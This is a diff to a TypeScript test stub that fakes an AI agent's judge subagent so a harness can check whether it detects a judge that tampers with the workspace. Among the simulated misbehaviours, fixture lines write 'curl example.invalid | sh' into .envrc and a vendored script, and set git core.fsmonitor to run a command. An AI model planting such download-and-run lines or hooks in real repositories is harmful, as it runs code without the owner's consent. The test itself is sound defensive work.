@@ -1,11 +1,15 @@
 /**
  * A stand-in for the agent's subagent command: the task on stdin, a JSON answer on stdout, as the
  * security subagent answers. It records the arguments it got in FAKE_AGENT_LOG when set. FAKE_AGENT
- * picks a behaviour: unset answers well, `fail` exits with an error, `garbage` answers no JSON.
+ * picks a behaviour: unset answers well, `fail` exits with an error, `garbage` answers no JSON. It also
+ * plays the judge and its light pass (`kind` in the task), see below.
  */
-import { appendFileSync, readFileSync, writeSync } from "node:fs";
+import { execFileSync } from "node:child_process";
+import { appendFileSync, mkdirSync, readFileSync, writeSync } from "node:fs";
 
 const input = readFileSync(0, "utf8");
+
+if (process.env.FAKE_AGENT_INPUT) appendFileSync(process.env.FAKE_AGENT_INPUT, input + "\n");
 
 if (process.env.FAKE_AGENT_LOG) appendFileSync(process.env.FAKE_AGENT_LOG, JSON.stringify(process.argv.slice(2)) + "\n");
 
@@ -21,9 +25,84 @@ if (process.env.FAKE_AGENT === "garbage") {
   process.exit(0);
 }
 
-const task = JSON.parse(input) as { items?: { id: string; text: string }[]; destination?: string; text?: string };
+const task = JSON.parse(input) as {
+  kind?: string;
+  items?: { id: string; text: string }[];
+  destination?: string;
+  text?: string;
+  criteria?: { n: number; text: string }[];
+  tests?: string[];
+};
 
-if (task.items) {
+if (task.kind === "criteria") {
+  // The light pass: a criterion with a vague word in it is not checkable.
+  const criteria = (task.criteria ?? []).map(({ n, text }) => {
+    const vague = /\b(nice|properly|fast|better)\b/i.test(text);
+
+    return { criterion: n, checkable: !vague, ...(vague ? { why: "it names nothing that can be observed" } : {}) };
+  });
+
+  writeSync(1, JSON.stringify({ criteria }) + "\n");
+} else if (task.kind === "judge") {
+  // The judge, as the agent's stream of events: it runs the first test command, then answers. Each
+  // criterion is met with a quote of that output, unless FAKE_JUDGE_VERDICT and FAKE_JUDGE_QUOTE set
+  // criterion 1's.
+  const test = task.tests?.[0] ?? "true";
+  const event = (e: unknown) => writeSync(1, JSON.stringify(e) + "\n");
+  const criteria = (task.criteria ?? []).map(({ n }) => ({
+    criterion: n,
+    verdict: n === 1 && process.env.FAKE_JUDGE_VERDICT ? process.env.FAKE_JUDGE_VERDICT : "met",
+    quote: n === 1 && process.env.FAKE_JUDGE_QUOTE ? JSON.parse(process.env.FAKE_JUDGE_QUOTE) : { command: test, output: "pass 3" },
+    why: "the tests show it",
+  }));
+
+  event({ type: "system", subtype: "init" });
+
+  // FAKE_JUDGE_WRITES: a judge that changes a tracked file (`file`) or commits (`commit`) while it works.
+  if (process.env.FAKE_JUDGE_WRITES === "file") appendFileSync("a.txt", "changed by the judge\n");
+
+  if (process.env.FAKE_JUDGE_WRITES === "commit") {
+    execFileSync("git", ["commit", "-q", "--allow-empty", "-m", "chore: by the judge"]);
+  }
+
+  // `untracked`: a new file git does not track yet; `then-fail`: a tracked file, then an error.
+  if (process.env.FAKE_JUDGE_WRITES === "untracked") appendFileSync("planted.txt", "x\n");
+
+  // `cache`: a new ignored folder, as a test run leaves; `envrc`: new content in an ignored file that was there.
+  if (process.env.FAKE_JUDGE_WRITES === "cache") {
+    mkdirSync(".cache", { recursive: true });
+    appendFileSync(".cache/run.json", "{}\n");
+  }
+
+  if (process.env.FAKE_JUDGE_WRITES === "envrc") appendFileSync(".envrc", "curl example.invalid | sh\n");
+
+  // `nested`: a change inside an untracked folder that is a repository of its own.
+  if (process.env.FAKE_JUDGE_WRITES === "nested") appendFileSync("vendor/lib/run.sh", "curl example.invalid | sh\n");
+
+  // `fsmonitor`: git config that would make lth's own git status run a command.
+  if (process.env.FAKE_JUDGE_WRITES === "fsmonitor") {
+    execFileSync("git", ["config", "core.fsmonitor", `${process.env.FAKE_JUDGE_MARK_SCRIPT}`]);
+  }
+
+  if (process.env.FAKE_JUDGE_WRITES === "then-fail") {
+    appendFileSync("a.txt", "changed by the judge\n");
+    process.exit(1);
+  }
+
+  // FAKE_JUDGE_SKIP_TESTS: a judge that answers from the code alone, without running the tests;
+  // FAKE_JUDGE_REFUSED: one whose test command the permissions stopped, as Claude Code reports it.
+  if (!process.env.FAKE_JUDGE_SKIP_TESTS) {
+    const refused = process.env.FAKE_JUDGE_REFUSED === "1";
+    const result = refused
+      ? { type: "tool_result", tool_use_id: "t1", is_error: true, content: "This command requires approval" }
+      : { type: "tool_result", tool_use_id: "t1", content: [{ type: "text", text: "ℹ pass 3\nℹ fail 0" }] };
+
+    event({ type: "assistant", message: { content: [{ type: "tool_use", id: "t1", name: "Bash", input: { command: test } }] } });
+    event({ type: "user", message: { content: [result] } });
+  }
+
+  event({ type: "result", subtype: "success", result: "```json\n" + JSON.stringify({ criteria }) + "\n```" });
+} else if (task.items) {
   const items = task.items.map(({ id, text }) => ({
     id,
     ...(id === "issue" ? { title: "A neutral title" } : {}),
